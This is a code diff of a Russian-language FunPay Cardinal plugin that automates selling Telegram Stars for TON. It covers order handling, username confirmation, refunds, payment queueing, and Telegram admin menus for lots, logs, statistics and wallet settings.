+    if e.message.author.lower() in ["funpay", my_user.lower()]:
+        return
+    if buyer_chat_id not in orders_info or not orders_info[buyer_chat_id]:
+        return
+    current_order = next(
+        (
+            o
+            for o in reversed(orders_info[buyer_chat_id])
+            if not o.get("completed", False)
+        ),
+        None,
+    )
+    if current_order is None:
         return
 
+    if e.message.text.strip().lower().startswith("!бэк"):
+        if (
+            current_order.get("completed", False)
+            or current_order.get("is_canceled", False)
+            or current_order.get("answered", False)
+        ):
+            return
+        c.account.refund(current_order["orderID"])
+        current_order["is_canceled"] = True
+        c.send_message(
+            buyer_chat_id,
+            sanitize_telegram_text(
+                "❌ Заказ отменен, средства возвращены. Вы не можете возобновить этот заказ. Для нового заказа оформите оплату заново."
+            ),
+        )
+        return
+
+    if current_order.get("is_canceled", False):
+        return
+
+    if current_order["username"] is None:
+        if not re.match(r"^@\w+$", e.message.text.strip()):
+            c.send_message(
+                e.message.chat_id,
+                sanitize_telegram_text(
+                    "❌ Неверный формат username. Пожалуйста, введите @username."
+                ),
+            )
+            return
+        username = e.message.text.strip()
+        current_order["username"] = username
+        current_order["confirmed"] = False
+        fragment_found_name = None
+        try:
+            search_payload = {
+                "query": username.replace("@", ""),
+                "quantity": 50,
+                "method": "searchStarsRecipient",
+            }
+            response_search = requests.post(url, headers=headers, data=search_payload)
+            response_search.raise_for_status()
+            data_search = response_search.json()
+            if data_search.get("ok"):
+                fragment_found_name = data_search.get("found", {}).get("name")
+        except:
+            pass
+        current_order["fragment_found_name"] = fragment_found_name
+
+        additional_info = (
+            f"\n⁡🚀 Telegram-ник: {mask_username(fragment_found_name)}" if fragment_found_name else ""
+        )
+        c.send_message(
+            e.message.chat_id,
+            sanitize_telegram_text(
+                f"⁡🚀 Username: {mask_username(username)}  {additional_info} \n\n"
+                "Если информация верна ✅, введите 'Да'. Если хотите изменить никнейм, напишите 'Нет'. Для возврата средств введите '!бэк'.\nНик в блюре для того чтобы FunPay не блокировал."
+            ),
+        )
+
+        return
+    if current_order["username"] is not None and not current_order["confirmed"]:
+        user_response = e.message.text.strip().lower()
+        if user_response == "да":
+            current_order["confirmed"] = True
+            current_order["answered"] = True
+            orderID = current_order["orderID"]
+            stars_quantity = current_order.get("stars_count", 50)
+            amount_rub = current_order.get("amount_rub", 0)
+            position = payment_processor.enqueue_payment(
+                c, buyer_chat_id, current_order["username"], stars_quantity, orderID, amount_rub
+            )
+            c.send_message(
+                buyer_chat_id,
+                sanitize_telegram_text(
+                    f"✅ Ваш заказ подтверждён ✅\n"
+                    f"Позиция в очереди: {position}."
+                ),
+            )
+        elif user_response == "нет":
+            current_order["answered"] = True
+            current_order["username"] = None
+            c.send_message(
+                e.message.chat_id,
+                sanitize_telegram_text("Пожалуйста, введите @username ещё раз."),
+            )
+        else:
+            c.send_message(
+                e.message.chat_id,
+                sanitize_telegram_text("Пожалуйста, ответьте 'Да' или 'Нет'."),
+            )
+
+
+def stars_auto(c: Cardinal, e, *args):
+    if isinstance(e, NewOrderEvent):
+        handle_new_order_stars(c, e, *args)
+    elif isinstance(e, NewMessageEvent):
+        handle_new_message_text(c, e, *args)
+
+
+def activate_lots(c: Cardinal, chat_id: int):
+    json_path = "storage/cache/auto_stars_id.json"
+    if not os.path.exists(json_path):
+        logger.error(f"Файл {json_path} не найден.")
+        c.send_message(
+            chat_id, sanitize_telegram_text(f"❌ Файл {json_path} не найден.")
+        )
+        return
     try:
-        status_url = f"{api_url}?action=status&order={twiboost_id}&key={api_key}"
-        status_resp = requests.get(status_url, timeout=10)
-        status_resp.raise_for_status()
-        status_data = status_resp.json()
+        with open(json_path, "r", encoding="utf-8") as file:
+            lot_ids: List[int] = json.load(file)
+        logger.debug(f"Загруженные ID лотов: {lot_ids}")
+    except json.JSONDecodeError as e:
+        logger.error(f"Ошибка декодирования JSON из файла {json_path}: {e}")
+        c.send_message(
+            chat_id, sanitize_telegram_text(f"❌ Ошибка декодирования JSON: {e}")
+        )
+        return
+    except Exception as e:
+        logger.error(f"Не удалось прочитать файл {json_path}: {e}")
+        c.send_message(
+            chat_id, sanitize_telegram_text(f"❌ Не удалось прочитать файл: {e}")
+        )
+        return
+    if not isinstance(lot_ids, list):
+        logger.error(f"Неверный формат данных в {json_path}. Ожидался список ID.")
+        c.send_message(chat_id, sanitize_telegram_text("❌ Неверный формат JSON."))
+        return
+    activated_lots = []
+    already_active = []
+    not_found = []
+    invalid_ids = []
+    errors = []
+    for lot_id in lot_ids:
+        if not isinstance(lot_id, int):
+            invalid_ids.append(lot_id)
+            continue
+        try:
+            fields = c.account.get_lot_fields(lot_id)
+            if fields is None:
+                not_found.append(lot_id)
+                continue
+            if fields.active:
+                already_active.append(lot_id)
+                continue
+            fields.active = True
+            c.account.save_lot(fields)
+            activated_lots.append(lot_id)
+        except Exception as e:
+            errors.append((lot_id, str(e)))
+    report = "✅ **Активация лотов завершена.**\n\n"
+    if activated_lots:
+        report += f"**Активированы**: {', '.join(map(str, activated_lots))}\n"
+    if already_active:
+        report += f"**Уже активны**: {', '.join(map(str, already_active))}\n"
+    if not_found:
+        report += f"**Не найдены**: {', '.join(map(str, not_found))}\n"
+    if invalid_ids:
+        report += f"**Неверные ID**: {', '.join(map(str, invalid_ids))}\n"
+    if errors:
+        error_details = "; ".join([f"{lot_id}: {err}" for lot_id, err in errors])
+        report += f"**Ошибки**: {error_details}\n"
+    c.telegram.bot.send_message(chat_id, sanitize_telegram_text(report))
 
-        charge = float(status_data.get("charge", "0"))
-        currency = status_data.get("currency", "USD")
 
-        net_profit = round(lot_price - charge, 2)
+def deactivate_lots(c: Cardinal, chat_id: int):
+    c.update_lots_and_categories()
+    try:
+        subcategory = c.account.get_subcategory(
+            FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+        )
+        my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+    except Exception as e:
+        c.send_message(
+            chat_id, sanitize_telegram_text(f"❌ Ошибка получения лотов: {e}")
+        )
+        return
+    if not my_lots:
+        c.send_message(chat_id, sanitize_telegram_text("ℹ️ Нет лотов для деактивации."))
+        return
+    deactivated_lots = []
+    already_inactive = []
+    errors = []
+    not_found = []
+    for lot_id, lot in my_lots.items():
+        if not isinstance(lot_id, int):
+            continue
+        try:
+            fields = c.account.get_lot_fields(lot_id)
+            if fields is None:
+                not_found.append(lot_id)
+                continue
+            if not fields.active:
+                already_inactive.append(lot_id)
+                continue
+            fields.active = False
+            c.account.save_lot(fields)
+            deactivated_lots.append(lot_id)
+        except Exception as e:
+            errors.append((lot_id, str(e)))
+    report = "✅ **Деактивация лотов завершена.**\n\n"
+    if deactivated_lots:
+        report += f"**Деактивированы**: {', '.join(map(str, deactivated_lots))}\n"
+    if already_inactive:
+        report += f"**Уже были неактивны**: {', '.join(map(str, already_inactive))}\n"
+    if not_found:
+        report += f"**Не найдены**: {', '.join(map(str, not_found))}\n"
+    if errors:
+        error_details = "; ".join([f"{lot_id}: {err}" for lot_id, err in errors])
+        report += f"**Ошибки**: {error_details}\n"
+    c.telegram.bot.send_message(USER_ID, sanitize_telegram_text(report))
 
-        order_data = c.account.get_order(order_id_funpay)
-        buyer_username = order_data.buyer_username
 
-        kb_ = InlineKeyboardMarkup()
-        order_url = f"https://funpay.com/orders/{order_id_funpay}/"
-        kb_.add(InlineKeyboardButton("Перейти к заказу", url=order_url))
+def stars(m: types.Message, c: Cardinal):
+    global RUNNING
+    if RUNNING:
+        c.telegram.bot.send_message(
+            m.chat.id, sanitize_telegram_text("🚨 Автопродажа TG STARS уже включена.")
+        )
+        return
+    RUNNING = True
+    future = asyncio.run_coroutine_threadsafe(
+        check_wallet_balance(), payment_processor.loop
+    )
+    try:
+        balance_ton = future.result(timeout=10)
+    except Exception as e:
+        c.telegram.bot.send_message(
+            m.chat.id,
+            sanitize_telegram_text("❌ Не удалось проверить баланс кошелька."),
+        )
+        RUNNING = False
+        return
+    c.telegram.bot.send_message(
+        m.chat.id,
+        sanitize_telegram_text(
+            f"🚀 Автопродажа TG STARS активирована. Баланс кошелька: {balance_ton} TON."
+        ),
+    )
 
-        notification_text = (
-            f"🚀 [AUTOSMM] Заказ #{order_id_funpay} начат!\n\n"
-            f"👤 Покупатель: {buyer_username}\n"
-            f"🔢 ID заказа: {order_id_funpay}\n"
-            f"💰 Сумма на FP: {lot_price} ₽\n"
-            f"💸 Сумма на сайте: {charge} {currency}\n"
-            f"✅ Чистая прибыль: {net_profit} ₽\n"
-            f"🔢 Кол-во: {real_amount}\n"
-            f"🔗 Ссылка: {link}"
+
+def off_stars(m: types.Message, c: Cardinal):
+    global RUNNING
+    if not RUNNING:
+        c.telegram.bot.send_message(
+            m.chat.id, sanitize_telegram_text("🛑 Автопродажа TG STARS уже отключена!")
+        )
+        return
+    RUNNING = False
+    c.telegram.bot.send_message(
+        m.chat.id, sanitize_telegram_text("🛑 Автопродажа TG STARS отключена.")
+    )
+
+
+def stars_config(c: Cardinal, m: types.Message):
+    try:
+        subcategory = c.account.get_subcategory(
+            FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+        )
+        my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+        active_lots = []
+        for lot_id, lot in my_lots.items():
+            fields = c.account.get_lot_fields(lot_id)
+            if fields and fields.active:
+                active_lots.append(lot_id)
+
+        today = datetime.datetime.now().strftime("%Y-%m-%d")
+        today_profit = stats_data.get(today, {}).get("total_profit", 0.0)
+        
+        keyboard = InlineKeyboardMarkup(row_width=2)
+
+        if RUNNING:
+            stop_button = InlineKeyboardButton(
+                text="🔴 Остановить автопродажу", callback_data="stop_stars"
+            )
+            keyboard.add(stop_button)
+        else:
+            start_button = InlineKeyboardButton(
+                text="🟢 Запустить автопродажу", callback_data="start_stars"
+            )
+            keyboard.add(start_button)
+
+        if active_lots:
+            deactivate_button = InlineKeyboardButton(
+                text="💤 Деактивировать лоты", callback_data="deactivate_lots"
+            )
+            keyboard.add(deactivate_button)
+        else:
+            activate_button = InlineKeyboardButton(
+                text="⚡️ Активировать лоты", callback_data="activate_lots"
+            )
+            keyboard.add(activate_button)
+
+        send_log_button = InlineKeyboardButton(text="📒 Логи", callback_data="send_log")
+        keyboard.add(send_log_button)
+
+        settings_button = InlineKeyboardButton(
+            text="⚙️ Доп. Настройки", callback_data="open_settings"
+        )
+        keyboard.add(settings_button)
+
+        stats_button = InlineKeyboardButton(
+            text="📊 Статистика", callback_data="autostars_show_stats"
+        )
+        keyboard.add(stats_button)
+
+        if RUNNING:
+            status_text = "🔵 Статус автопродажи: АКТИВЕН"
+        else:
+            status_text = "⚪️ Статус автопродажи: НЕАКТИВЕН"
+
+        message_text = (
+            "🔧 Конфигурация AutoStars\n\n"
+            f"{status_text}\n"
+            f"💰 Прибыль за сегодня: {today_profit:.2f} руб\n\n"
+            "Выберите нужное действие:"
         )
 
         c.telegram.bot.send_message(
-            notification_chat_id,
-            notification_text,
-            reply_markup=kb_
+            m.chat.id, text=message_text, reply_markup=keyboard
+        )
+    except Exception as e:
+        c.telegram.bot.send_message(
+            m.chat.id, sanitize_telegram_text("❌ Произошла ошибка при проверке лотов.")
         )
 
-    except Exception as ex:
-        logger.error(f"Ошибка при отправке уведомления о начале заказа: {ex}")
 
+def handle_status_command(c: Cardinal, e: NewMessageEvent):
+    text = e.message.text.strip()
+    parts = text.split(" ", 1)
+    if len(parts) > 1 and parts[1].strip():
+        date_str = parts[1].strip()
+    else:
+        date_str = datetime.datetime.now().strftime("%Y-%m-%d")
 
-def process_link_without_confirmation(c: Cardinal, data: Dict):
-    """
-    Обрабатывает ссылку без подтверждения или после получения подтверждения.
-    """
-    link_ = data["link"]
-    service_id = data["service_id"]
-    real_amount = data["real_amount"]
-    order_id_funpay = data["order_id_funpay"]
-    buyer_chat_id = data["chat_id"]
-    service_number = data["service_number"]
-    lot_price = data["price"]
-
-    cfg = load_config()
-    service_cfg = cfg["services"].get(str(service_number))
-    if not service_cfg:
-        logger.error(f"Нет настроек для service_number={service_number}")
-        c.send_message(buyer_chat_id, f"❌ Ошибка: нет настроек для service_number={service_number}.")
-        refund_order(c, order_id_funpay, buyer_chat_id,
-                     reason="Ошибка конфигурации.",
-                     detailed_reason=f"Нет настроек для service_number={service_number}.")
+    if date_str not in stats_data:
+        msg = (
+            f"Статистика за {date_str} отсутствует.\n"
+            "Вероятно, не было транзакций или дата указана неверно."
+        )
+        c.send_message(e.message.chat_id, msg)
         return
-    api_url = service_cfg["api_url"]
-    api_key = service_cfg["api_key"]
-    encoded_link = quote(link_, safe="")
-    url_req = f"{api_url}?action=add&service={service_id}&link={encoded_link}&quantity={real_amount}&key={api_key}"
 
-    try:
-        resp_ = requests.get(url_req)
-        resp_.raise_for_status()
-        j_ = resp_.json()
-        if "order" in j_:
-            twiboost_id = j_["order"]
-            chistota = float(lot_price)
+    image_stream = generate_order_graph(date_str)
+    if image_stream is None:
+        c.send_message(e.message.chat_id, "Статистика за эту дату отсутствует.")
+        return
 
-            save_order_data(
-                buyer_chat_id,
-                order_id_funpay,
-                twiboost_id,
-                "pending",
-                chistota,
-                link_,
-                real_amount,
-                service_number
-            )
-
-            send_order_started_notification(
-                c,
-                order_id_funpay,
-                twiboost_id,
-                link_,
-                api_url,
-                api_key,
-                lot_price,
-                real_amount
-            )
-
-            check_order_status(c, twiboost_id, buyer_chat_id, link_, order_id_funpay)
-
-            msg_confirmation = cfg["messages"]["after_confirmation"].format(
-                twiboost_id=twiboost_id,
-                link=link_
-            )
-            c.send_message(buyer_chat_id, msg_confirmation)
-            waiting_for_link.pop(str(order_id_funpay), None)
-        else:
-            logger.error(f"Нет 'order' в ответе: {j_}")
-            refund_order(
-                c,
-                order_id_funpay,
-                buyer_chat_id,
-                reason="Ошибка при создании заказа.",
-                detailed_reason=f"Ошибка при создании заказа: нет 'order' в ответе API. Ответ: {j_}"
-            )
-
-    except requests.exceptions.RequestException as req_ex:
-        logger.error(f"Ошибка сети при создании заказа #{order_id_funpay}: {req_ex}")
-        refund_order(
-            c,
-            order_id_funpay,
-            buyer_chat_id,
-            reason="Сетевая ошибка.",
-            detailed_reason=f"Сетевая ошибка при создании заказа: {req_ex}"
-        )
-    except ValueError as val_ex:
-        logger.error(f"ValueError при обработке ответа заказа #{order_id_funpay}: {val_ex}")
-        refund_order(
-            c,
-            order_id_funpay,
-            buyer_chat_id,
-            reason="Неверный формат данных.",
-            detailed_reason=f"Неверный формат данных от API: {val_ex}"
-        )
-    except Exception as ex:
-        logger.error(f"Неизвестная ошибка при создании заказа #{order_id_funpay}: {ex}")
-        refund_order(
-            c,
-            order_id_funpay,
-            buyer_chat_id,
-            reason="Неизвестная ошибка.",
-            detailed_reason=f"Неизвестная ошибка при создании заказа: {ex}"
-        )
+    c.account.send_image(e.message.chat_id, image_stream, chat_name=e.message.chat_name)
 
 
-def start_auto_lots_sender(c: Cardinal):
-    """
-    Отправляет файл auto_lots.json на заданный chat_id с заданной периодичностью
-    """
-    global RUNNING
+def init_commands(c: Cardinal):
+    c.add_telegram_commands(
+        UUID,
+        [
+            ("stars_config", "настройка автопродажи тг старсов", True),
+        ],
+    )
+    c.telegram.msg_handler(lambda m: stars_config(c, m), commands=["stars_config"])
 
-    logger.info("Запуск потока отправки auto_lots.json")
-
-    while RUNNING:
+    @c.telegram.bot.callback_query_handler(
+        func=lambda call: call.data
+        in [
+            "start_stars",
+            "stop_stars",
+            "activate_lots",
+            "deactivate_lots",
+            "send_log",
+            "open_settings",
+            "edit_message",
+            "edit_api_key",
+            "edit_hash",
+            "edit_cookie",
+            "edit_mnemonic",
+            "cancel",
+            "back_to_main",
+            "toggle_refund_mode",
+            "toggle_notification",
+            "edit_address",
+            "edit_destination_address",
+            "edit_ton_api",
+            "edit_user_id",
+            "edit_ton_rate_api",
+            "autostars_show_stats",
+            "autostars_overall_stats",
+            "autostars_quantities_stats",
+            "autostars_profit_stats"
+        ]
+    )
+    def handle_config_callback(call):
+        global RUNNING
+        data = call.data
+        chat_id = call.message.chat.id
+        message_id = call.message.message_id
+        callback_query_id = call.id
         try:
-            cfg = load_config()
-            chat_id = cfg.get("notification_chat_id")
-            send_auto_lots = cfg.get("send_auto_lots", True)
-            interval_minutes = cfg.get("send_auto_lots_interval", 30)
+            c.telegram.bot.answer_callback_query(callback_query_id)
+        except:
+            pass
+        try:
+            if data == "start_stars":
+                future = asyncio.run_coroutine_threadsafe(
+                    check_wallet_balance(), payment_processor.loop
+                )
+                try:
+                    balance_ton = future.result(timeout=10)
+                except Exception as e:
+                    c.telegram.bot.send_message(
+                        chat_id,
+                        sanitize_telegram_text(
+                            "❌ Не удалось проверить баланс кошелька."
+                        ),
+                    )
+                    return
+                RUNNING = True
+                c.telegram.bot.send_message(
+                    chat_id,
+                    sanitize_telegram_text(
+                        f"🚀 Автопродажа TG STARS активирована. Количество TON: {balance_ton}"
+                    ),
+                )
+                keyboard = InlineKeyboardMarkup(row_width=2)
+                stop_button = InlineKeyboardButton(
+                    text="🔴 Остановить автопродажу", callback_data="stop_stars"
+                )
+                keyboard.add(stop_button)
+                subcategory = c.account.get_subcategory(
+                    FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+                )
+                my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+                active_lots = [
+                    lot_id
+                    for lot_id, lot in my_lots.items()
+                    if c.account.get_lot_fields(lot_id).active
+                ]
+                if active_lots:
+                    deactivate_button = InlineKeyboardButton(
+                        text="💤 Деактивировать лоты", callback_data="deactivate_lots"
+                    )
+                    keyboard.add(deactivate_button)
+                else:
+                    activate_button = InlineKeyboardButton(
+                        text="⚡️ Активировать лоты", callback_data="activate_lots"
+                    )
+                    keyboard.add(activate_button)
+                send_log_button = InlineKeyboardButton(
+                    text="📒 Логи", callback_data="send_log"
+                )
+                keyboard.add(send_log_button)
+                settings_button = InlineKeyboardButton(
+                    text="⚙️ Доп. Настройки", callback_data="open_settings"
+                )
+                keyboard.add(settings_button)
+                stats_button = InlineKeyboardButton(
+                    text="📊 Статистика", callback_data="autostars_show_stats"
+                )
+                keyboard.add(stats_button)
+                
+                today = datetime.datetime.now().strftime("%Y-%m-%d")
+                today_profit = stats_data.get(today, {}).get("total_profit", 0.0)
+                
+                message_text = (
+                    "🔧 Конфигурация AutoStars\n\n"
+                    "🔵 Статус автопродажи: АКТИВЕН\n"
+                    f"💰 Прибыль за сегодня: {today_profit:.2f} руб\n\n"
+                    "Выберите нужное действие:"
+                )
+                try:
+                    c.telegram.bot.edit_message_text(
+                        chat_id=chat_id,
+                        message_id=message_id,
+                        text=message_text,
+                        reply_markup=keyboard,
+                    )
+                except:
+                    pass
 
-            if chat_id and send_auto_lots and os.path.exists(CONFIG_PATH):
-                if c.telegram and c.telegram.bot:
+            elif data == "stop_stars":
+                RUNNING = False
+                c.telegram.bot.send_message(
+                    chat_id,
+                    sanitize_telegram_text("🛑 Автопродажа TG STARS отключена."),
+                )
+                keyboard = InlineKeyboardMarkup(row_width=2)
+                start_button = InlineKeyboardButton(
+                    text="🟢 Запустить автопродажу", callback_data="start_stars"
+                )
+                keyboard.add(start_button)
+                subcategory = c.account.get_subcategory(
+                    FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+                )
+                my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+                active_lots = [
+                    lot_id
+                    for lot_id, lot in my_lots.items()
+                    if c.account.get_lot_fields(lot_id).active
+                ]
+                if active_lots:
+                    deactivate_button = InlineKeyboardButton(
+                        text="💤 Деактивировать лоты", callback_data="deactivate_lots"
+                    )
+                    keyboard.add(deactivate_button)
+                else:
+                    activate_button = InlineKeyboardButton(
+                        text="⚡️ Активировать лоты", callback_data="activate_lots"
+                    )
+                    keyboard.add(activate_button)
+                send_log_button = InlineKeyboardButton(
+                    text="📒 Логи", callback_data="send_log"
+                )
+                keyboard.add(send_log_button)
+                settings_button = InlineKeyboardButton(
+                    text="⚙️ Доп. Настройки", callback_data="open_settings"
+                )
+                keyboard.add(settings_button)
+                stats_button = InlineKeyboardButton(
+                    text="📊 Статистика", callback_data="autostars_show_stats"
+                )
+                keyboard.add(stats_button)
+                
+                #KaDerix
+                today = datetime.datetime.now().strftime("%Y-%m-%d")
+                today_profit = stats_data.get(today, {}).get("total_profit", 0.0)
+                
+                message_text = (
+                    "🔧 Конфигурация AutoStars\n\n"
+                    "⚪️ Статус автопродажи: НЕАКТИВЕН\n"
+                    f"💰 Прибыль за сегодня: {today_profit:.2f} руб\n\n"
+                    "Выберите нужное действие:"
+                )
+                try:
+                    c.telegram.bot.edit_message_text(
+                        chat_id=chat_id,
+                        message_id=message_id,
+                        text=message_text,
+                        reply_markup=keyboard,
+                    )
+                except:
+                    pass
+
+            elif data == "activate_lots":
+                activate_lots(c, chat_id)
+                keyboard = InlineKeyboardMarkup(row_width=2)
+                if RUNNING:
+                    stop_button = InlineKeyboardButton(
+                        text="🔴 Остановить автопродажу", callback_data="stop_stars"
+                    )
+                    keyboard.add(stop_button)
+                else:
+                    start_button = InlineKeyboardButton(
+                        text="🟢 Запустить автопродажу", callback_data="start_stars"
+                    )
+                    keyboard.add(start_button)
+                deactivate_button = InlineKeyboardButton(
+                    text="💤 Деактивировать лоты", callback_data="deactivate_lots"
+                    )
+                keyboard.add(deactivate_button)
+                send_log_button = InlineKeyboardButton(
+                    text="📒 Логи", callback_data="send_log"
+                )
+                keyboard.add(send_log_button)
+                settings_button = InlineKeyboardButton(
+                    text="⚙️ Доп. Настройки", callback_data="open_settings"
+                )
+                keyboard.add(settings_button)
+                stats_button = InlineKeyboardButton(
+                    text="📊 Статистика", callback_data="autostars_show_stats"
+                )
+                keyboard.add(stats_button)
+                
+                today = datetime.datetime.now().strftime("%Y-%m-%d")
+                today_profit = stats_data.get(today, {}).get("total_profit", 0.0)
+                
+                message_text = (
+                    "🔧 Конфигурация AutoStars\n\n"
+                    f"{'🔵 Статус автопродажи: АКТИВЕН' if RUNNING else '⚪️ Статус автопродажи: НЕАКТИВЕН'}\n"
+                    f"💰 Прибыль за сегодня: {today_profit:.2f} руб\n\n"
+                    "Выберите нужное действие:"
+                )
+                try:
+                    c.telegram.bot.edit_message_text(
+                        chat_id=chat_id,
+                        message_id=message_id,
+                        text=message_text,
+                        reply_markup=keyboard,
+                    )
+                except:
+                    pass
+
+            elif data == "deactivate_lots":
+                deactivate_lots(c, chat_id)
+                keyboard = InlineKeyboardMarkup(row_width=2)
+                if RUNNING:
+                    stop_button = InlineKeyboardButton(
+                        text="🔴 Остановить автопродажу", callback_data="stop_stars"
+                    )
+                    keyboard.add(stop_button)
+                else:
+                    start_button = InlineKeyboardButton(
+                        text="🟢 Запустить автопродажу", callback_data="start_stars"
+                    )
+                    keyboard.add(start_button)
+                activate_button = InlineKeyboardButton(
+                    text="⚡️ Активировать лоты", callback_data="activate_lots"
+                )
+                keyboard.add(activate_button)
+                send_log_button = InlineKeyboardButton(
+                    text="📒 Логи", callback_data="send_log"
+                )
+                keyboard.add(send_log_button)
+                settings_button = InlineKeyboardButton(
+                    text="⚙️ Доп. Настройки", callback_data="open_settings"
+                )
+                keyboard.add(settings_button)
+                stats_button = InlineKeyboardButton(
+                    text="📊 Статистика", callback_data="autostars_show_stats"
+                )
+                keyboard.add(stats_button)
+                
+                today = datetime.datetime.now().strftime("%Y-%m-%d")
+                today_profit = stats_data.get(today, {}).get("total_profit", 0.0)
+                
+                message_text = (
+                    "🔧 Конфигурация AutoStars\n\n"
+                    f"{'🔵 Статус автопродажи: АКТИВЕН' if RUNNING else '⚪️ Статус автопродажи: НЕАКТИВЕН'}\n"
+                    f"💰 Прибыль за сегодня: {today_profit:.2f} руб\n\n"
+                    "Выберите нужное действие:"
+                )
+                try:
+                    c.telegram.bot.edit_message_text(
+                        chat_id=chat_id,
+                        message_id=message_id,
+                        text=sanitize_telegram_text(message_text),
+                        reply_markup=keyboard,
+                    )
+                except:
+                    pass
+
+            elif data == "send_log":
+                log_file_path = "auto.log"
+                if not os.path.exists(log_file_path):
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("❌ Файл логов не найден.")
+                    )
+                    return
+                try:
+                    with open(log_file_path, "rb") as log_file:
+                        c.telegram.bot.send_document(
+                            chat_id, document=log_file, caption="📄 Ваш лог AutoStars"
+                        )
+                except Exception as e:
+                    c.telegram.bot.send_message(
+                        chat_id,
+                        sanitize_telegram_text(f"❌ Не удалось отправить лог: {e}"),
+                    )
+
+            elif data == "open_settings":
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                edit_address_button = InlineKeyboardButton(
+                    text="📭 Адрес кошелька (отправитель)", callback_data="edit_address"
+                )
+                keyboard.add(edit_address_button)
+                edit_destination_button = InlineKeyboardButton(
+                    text="📬 Адрес кошелька (получатель)", callback_data="edit_destination_address"
+                )
+                keyboard.add(edit_destination_button)
+                edit_ton_api_button = InlineKeyboardButton(
+                    text="🔑 TON API", callback_data="edit_ton_api"
+                )
+                keyboard.add(edit_ton_api_button)
+                edit_ton_rate_button = InlineKeyboardButton(
+                    text="📈 API курса TON", callback_data="edit_ton_rate_api"
+                )
+                keyboard.add(edit_ton_rate_button)
+                edit_hash_button = InlineKeyboardButton(
+                    text="🔑 Хэш", callback_data="edit_hash"
+                )
+                keyboard.add(edit_hash_button)
+                edit_cookie_button = InlineKeyboardButton(
+                    text="🍪 Куки", callback_data="edit_cookie"
+                )
+                keyboard.add(edit_cookie_button)
+                edit_mnemonic_button = InlineKeyboardButton(
+                    text="🔐 Слова", callback_data="edit_mnemonic"
+                )
+                keyboard.add(edit_mnemonic_button)
+                edit_user_id_button = InlineKeyboardButton(
+                    text="🆔 Telegram ID", callback_data="edit_user_id"
+                )
+                keyboard.add(edit_user_id_button)
+                refund_mode_text = (
+                    "Вручную" if config["AUTO_REFUND"] is False else "Автоматически"
+                )
+                toggle_refund_mode_button = InlineKeyboardButton(
+                    text=f"🤖 Режим возврата: {refund_mode_text}",
+                    callback_data="toggle_refund_mode",
+                )
+                keyboard.add(toggle_refund_mode_button)
+                
+                notification_status = "🔔 Вкл" if config["SEND_SUCCESS_NOTIFICATION"] else "🔕 Выкл"
+                toggle_notification_button = InlineKeyboardButton(
+                    text=f"Уведомления: {notification_status}",
+                    callback_data="toggle_notification"
+                )
+                keyboard.add(toggle_notification_button)
+                
+                back_button = InlineKeyboardButton(
+                    text="⬅️ Назад", callback_data="back_to_main"
+                )
+                keyboard.add(back_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        "⚙️ Дополнительные настройки. Выберите параметр для изменения:"
+                    ),
+                    reply_markup=keyboard,
+                )
+                
+            elif data == "toggle_notification":
+                config["SEND_SUCCESS_NOTIFICATION"] = not config["SEND_SUCCESS_NOTIFICATION"]
+                with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                    json.dump(config, f, indent=4, ensure_ascii=False)
+                
+                notification_status = "🔔 Вкл" if config["SEND_SUCCESS_NOTIFICATION"] else "🔕 Выкл"
+                
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                edit_address_button = InlineKeyboardButton(
+                    text="📭 Адрес кошелька (отправитель)", callback_data="edit_address"
+                )
+                keyboard.add(edit_address_button)
+                edit_destination_button = InlineKeyboardButton(
+                    text="📬 Адрес кошелька (получатель)", callback_data="edit_destination_address"
+                )
+                keyboard.add(edit_destination_button)
+                edit_ton_api_button = InlineKeyboardButton(
+                    text="🔑 TON API", callback_data="edit_ton_api"
+                )
+                keyboard.add(edit_ton_api_button)
+                edit_ton_rate_button = InlineKeyboardButton(
+                    text="📈 API курса TON", callback_data="edit_ton_rate_api"
+                )
+                keyboard.add(edit_ton_rate_button)
+                edit_hash_button = InlineKeyboardButton(
+                    text="🔑 Хэш", callback_data="edit_hash"
+                )
+                keyboard.add(edit_hash_button)
+                edit_cookie_button = InlineKeyboardButton(
+                    text="🍪 Куки", callback_data="edit_cookie"
+                )
+                keyboard.add(edit_cookie_button)
+                edit_mnemonic_button = InlineKeyboardButton(
+                    text="🔐 Слова", callback_data="edit_mnemonic"
+                )
+                keyboard.add(edit_mnemonic_button)
+                edit_user_id_button = InlineKeyboardButton(
+                    text="🆔 Telegram ID", callback_data="edit_user_id"
+                )
+                keyboard.add(edit_user_id_button)
+                refund_mode_text = (
+                    "Вручную" if config["AUTO_REFUND"] is False else "Автоматически"
+                )
+                toggle_refund_mode_button = InlineKeyboardButton(
+                    text=f"🤖 Режим возврата: {refund_mode_text}",
+                    callback_data="toggle_refund_mode",
+                )
+                keyboard.add(toggle_refund_mode_button)
+                toggle_notification_button = InlineKeyboardButton(
+                    text=f"Уведомления: {notification_status}",
+                    callback_data="toggle_notification"
+                )
+                keyboard.add(toggle_notification_button)
+                back_button = InlineKeyboardButton(
+                    text="⬅️ Назад", callback_data="back_to_main"
+                )
+                keyboard.add(back_button)
+                
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        "⚙️ Дополнительные настройки. Выберите параметр для изменения:"
+                    ),
+                    reply_markup=keyboard
+                )
+
+            elif data == "toggle_refund_mode":
+                config["AUTO_REFUND"] = not config["AUTO_REFUND"]
+                with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                    json.dump(config, f, indent=4, ensure_ascii=False)
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                edit_address_button = InlineKeyboardButton(
+                    text="📭 Адрес кошелька (отправитель)", callback_data="edit_address"
+                )
+                keyboard.add(edit_address_button)
+                edit_destination_button = InlineKeyboardButton(
+                    text="📬 Адрес кошелька (получатель)", callback_data="edit_destination_address"
+                )
+                keyboard.add(edit_destination_button)
